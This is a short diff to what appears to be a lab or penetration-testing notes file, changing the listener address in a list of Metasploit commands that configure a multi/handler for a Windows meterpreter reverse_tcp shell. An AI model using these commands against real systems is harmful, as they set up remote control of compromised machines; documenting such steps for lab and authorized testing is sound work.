@@ -32,7 +32,7 @@
    * `msfconsole -q`
    * `use exploit/multi/handler`
    * `set payload windows/x64/meterpreter/reverse_tcp`
-   * `set LHOST 10.0.17.39`
+   * `set LHOST 10.0.17.49`
    * `set LPORT 6666`
    * `exploit -j`
 
